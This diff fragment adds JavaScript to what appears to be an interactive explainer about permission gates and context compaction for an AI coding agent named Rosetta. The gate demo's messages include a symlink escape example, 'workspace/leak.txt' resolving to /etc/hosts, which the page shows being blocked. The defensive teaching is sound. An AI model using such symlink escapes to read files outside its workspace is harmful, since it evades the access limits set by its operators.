+    msg = 'BLOCKED AT GATE 1 (Path Jail) — PermissionError\n' +
+          'Call: ' + tool + '(' + arg + ')\n' +
+          'Why: Path.resolve() landed outside workspace/. Even in mode="' + mode + '", jail escapes NEVER pass.';
+  } else if (kind === 'symlink-escape') {
+    cls = 'deny';
+    msg = 'BLOCKED AT GATE 1 (Symlink Escape) — PermissionError\n' +
+          'Call: read_file("workspace/leak.txt") -> resolves to /etc/hosts\n' +
+          'Why: .resolve() follows symlinks BEFORE .is_relative_to(jail_root). String prefix checks would have failed here!';
+  } else if (kind === 'shell-deny') {
+    cls = 'deny';
+    msg = 'BLOCKED AT GATE 2 (Shell Deny List) — PermissionError\n' +
+          'Call: run_shell(' + arg + ')\n' +
+          'Why: Matched DENY_PATTERNS. The shell deny list outranks mode="' + mode + '" — even allow mode cannot run destructive commands.';
+  } else if (kind === 'read-safe') {
+    cls = 'allow';
+    msg = 'ALLOWED (Gate 1 OK · Read-Only Tool)\n' +
+          'Call: ' + tool + '(' + arg + ')\n' +
+          'Why: Resolves cleanly inside workspace/ and is in READ_ONLY_TOOLS, so it works safely in allow, ask, and deny modes.';
+  } else if (kind === 'write-safe') {
+    if (mode === 'allow') {
+      cls = 'allow';
+      msg = 'ALLOWED AT GATE 3 (mode="allow")\nCall: ' + tool + '(' + arg + ')\nWhy: Passed Path Jail + Deny List, and mode="allow" permits workspace mutations automatically.';
+    } else if (mode === 'ask') {
+      cls = 'ask';
+      msg = 'PROMPT HUMAN AT GATE 3 (mode="ask")\nCall: ' + tool + '(' + arg + ')\nTerminal prompt: Allow ' + tool + '(' + arg + ')? [y/N]: _\nOnly executes if the human types y.';
+    } else {
+      cls = 'deny';
+      msg = 'BLOCKED AT GATE 3 (mode="deny") — PermissionError\nCall: ' + tool + '(' + arg + ')\nWhy: deny mode turns Rosetta into a safe read-only analyst. Returned to model as "Error: PermissionError: Blocked by deny mode".';
+    }
+  }
+  box.className = 'gate-verdict ' + cls;
+  box.innerText = msg;
+}
+
+var cmpTurns = [
+  { role: 'system', text: 'ROSETTA.md + 1-line SKILL index', tok: 450 }
+];
+var cmpCounter = 0;
+var CMP_WINDOW = 4000;
+var CMP_BUDGET = 2400; // 60%
+
+function renderCompactor(note) {
+  var total = cmpTurns.reduce(function(a, b){ return a + b.tok; }, 0);
+  var pct = Math.min(100, Math.round((total / CMP_WINDOW) * 100));
+  var fill = document.getElementById('cmp-fill');
+  if (!fill) return;
+  fill.style.width = pct + '%';
+  fill.className = 'meter-fill' + (pct >= 60 ? ' hot' : (pct >= 45 ? ' warn' : ''));
+  document.getElementById('cmp-stats').textContent =
+    total + ' / ' + CMP_WINDOW + ' tokens (' + pct + '% — 60% compaction threshold = ' + CMP_BUDGET + ' tok)' + (note ? ' · ' + note : '');
+  document.getElementById('cmp-list').innerHTML = cmpTurns.map(function(m){
+    var cls = m.role === 'system' ? 'tool' : (m.role === 'summary' ? 'assistant' : 'user');
+    return '<div class="msg-pill ' + cls + '"><b>' + m.role + '</b> (' + m.tok + ' tok): ' + m.text + '</div>';
+  }).join('');
+}
+
+function cmpAddTurn() {
+  cmpCounter++;
+  cmpTurns.push({ role: 'turn-' + cmpCounter, text: 'read_file + test output + edit diff (step #' + cmpCounter + ')', tok: 480 });
+  var total = cmpTurns.reduce(function(a, b){ return a + b.tok; }, 0);
+  var note = '';
+  if (total > CMP_BUDGET && cmpTurns.length > 5) {
+    var sys = cmpTurns[0];
+    var tail = cmpTurns.slice(-4);
+    var olderCount = cmpTurns.length - 5;
+    var summary = { role: 'summary', text: '[Compacted Context Summary] Folded ' + olderCount + ' earlier turns into concise bullet notes', tok: 220 };
+    cmpTurns = [sys, summary].concat(tail);
+    note = 'COMPACTED! Freed old turns while keeping System + Last 4 Turns whole.';
+  }
+  renderCompactor(note);
+}
+
+function cmpReset() {
+  cmpCounter = 0;
+  cmpTurns = [{ role: 'system', text: 'ROSETTA.md + 1-line SKILL index', tok: 450 }];
+  renderCompactor('Fresh conversation');
+}
+
+window.addEventListener('DOMContentLoaded', function(){
+  if (document.getElementById('cmp-fill')) renderCompactor('Fresh conversation');
+});
 </script>
 </body>
 </html>
